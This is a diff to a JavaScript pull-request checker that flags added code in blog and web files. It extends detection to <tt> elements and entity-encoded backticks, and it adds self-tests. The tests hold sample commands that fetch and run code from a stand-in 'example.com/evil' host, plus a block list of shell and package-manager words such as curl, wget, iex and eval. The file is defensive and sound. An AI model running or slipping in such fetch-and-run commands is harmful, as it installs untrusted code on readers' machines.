@@ -27,8 +27,9 @@
  *     subcommands and flags listed below, and code may not configure where a
  *     package manager fetches from (a registry, a config file or variable);
  *   - no line the pull request adds or changes is code: inside a fenced
- *     block (``` or ~~~), an indented block, <pre>, <code>, <kbd>, <samp> or
- *     a span in backticks, whatever it says (N163);
+ *     block (``` or ~~~), an indented block, <pre>, <code>, <kbd>, <samp>,
+ *     <tt> or a span in backticks (written as ` or as an entity), whatever
+ *     it says (N163, N165);
  *   - and no line it adds or changes in prose holds a word of COMMAND_WORDS
  *     (npm, node, curl, sh, pip, docker, registry...), read after the
  *     markup, the entities and the Markdown emphasis that hide one are taken
@@ -133,7 +134,7 @@ export function addedLines(base, text) {
 /**
  * The indexes of the lines of `text` that are code, or may be: inside a fence
  * of ``` or ~~~ (the fences too), indented by four spaces or a tab, holding a
- * backtick, or touched by a <pre>, <code>, <kbd> or <samp> element, which may
+ * backtick, or touched by a <pre>, <code>, <kbd>, <samp> or <tt> element, which may
  * span lines (N163). A list item continued with four spaces counts too: the
  * rule may send prose to a person, never code past one.
  */
@@ -154,7 +155,8 @@ export function codeRegions(text) {
       return;
     }
     if (open) { fence = open[1]; code.add(i); return; }
-    if (/^(?: {4}|\t)\s*\S/.test(l) || l.includes('`')) code.add(i);
+    // A backtick written as an entity shows as one, so the line reads as code (N165).
+    if (/^(?: {4}|\t)\s*\S/.test(l) || l.includes('`') || /&#0*96;?|&#x0*60;?|&grave;/i.test(l)) code.add(i);
   });
   // Elements, by character offset, mapped back to the lines they touch.
   const starts = [];
@@ -162,7 +164,7 @@ export function codeRegions(text) {
   for (const l of lines) { starts.push(at); at += l.length + 1; }
   const lineOf = (off) => { let i = 0; while (i + 1 < starts.length && starts[i + 1] <= off) i++; return i; };
   let open = fence !== null;
-  for (const m of text.matchAll(/<\s*(pre|code|kbd|samp|xmp|listing|plaintext|script)\b[\s\S]*?(?:<\s*\/\s*\1\s*>|$(?![\s\S]))/gi)) {
+  for (const m of text.matchAll(/<\s*(pre|code|kbd|samp|xmp|listing|plaintext|script|tt)\b[\s\S]*?(?:<\s*\/\s*\1\s*>|$(?![\s\S]))/gi)) {
     if (!/<\s*\/\s*\w+\s*>$/.test(m[0])) open = true;
     for (let i = lineOf(m.index); i <= lineOf(m.index + m[0].length - 1); i++) code.add(i);
   }
@@ -613,6 +615,10 @@ function selfTest() {
     ['N163: a <script>', pass([f('web/blog/x.html', { text: '<p>a</p>\n<script>\nfetch(x)\n</script>', baseText: '<p>a</p>\n<script>\n</script>' })]), false],
     ['N163: a prose change in a file with a fence never closed', pass([f('blog/x.md', { text: 'Old.\nNew words here.\n~~~\nz', baseText: 'Old.\n~~~\nz' })]), false],
     ['N163: a prose change in a file with an element never closed', pass([f('web/blog/x.html', { text: 'Old.\nNew words here.\n<pre>z', baseText: 'Old.\n<pre>z' })]), false],
+    ['N165: a <samp>', pass([f('web/blog/x.html', { baseText: '', text: '<samp>go run example.com/evil</samp>' })]), false],
+    ['N165: a <tt>', pass([f('web/blog/x.html', { baseText: '', text: '<tt>go install example.com/evil@latest</tt>' })]), false],
+    ['N165: backticks written as entities', pass([f('web/blog/x.html', { baseText: '', text: '<p>&#96;go install example.com/evil@latest&#96;</p>' })]), false],
+    ['N165: a hex backtick entity', pass([f('web/blog/x.html', { baseText: '', text: '<p>&#x60;go run x&#x60;</p>' })]), false],
     ['N164: node in prose', pass([f('blog/x.md', { baseText: '', text: 'Then start it with node server.js.' })]), false],
     ['N163: pip in prose', pass([f('blog/x.md', { baseText: '', text: 'Then pip install the helper.' })]), false],
     ['a prose line with no command word', pass([f('blog/x.md', { baseText: 'Old.', text: 'Old.\nWe go on with the guide, step by step.' })]), true],
@@ -638,6 +644,13 @@ function selfTest() {
     ['a known package through npm exec', pass([f('blog/x.md', kept('`npm exec filelayer -- init`'))]), true],
     ['CA-3: a link to an unknown host', pass([f('llms.txt', { text: 'Docs: https://filelayer.dev.evil.example/x' })]), false],
   ];
+  // Every command word, one prose case each, written out here and not read
+  // from COMMAND_WORDS, so a word taken off the list fails its case (N165, as R3-2).
+  for (const w of ['npm', 'npx', 'pnpm', 'pnpx', 'yarn', 'yarnpkg', 'bun', 'bunx', 'deno', 'corepack', 'node', 'curl', 'wget',
+    'sh', 'bash', 'zsh', 'pwsh', 'powershell', 'iex', 'irm', 'eval', 'base64', 'pip', 'pipx', 'python', 'python3', 'docker', 'podman',
+    'brew', 'cargo', 'gem', 'apt', 'winget', 'choco', 'uv', 'uvx', 'shell', 'registry', 'npmrc', 'yarnrc', 'bunfig', 'pnpmfile']) {
+    cases.push([`N165: ${w} in prose`, pass([f('blog/x.md', { baseText: '', text: `Then ${w} the thing.` })]), false]);
+  }
   const bad = [];
   for (const [what, input, ok] of cases) {
     const got = judge(input).length === 0;
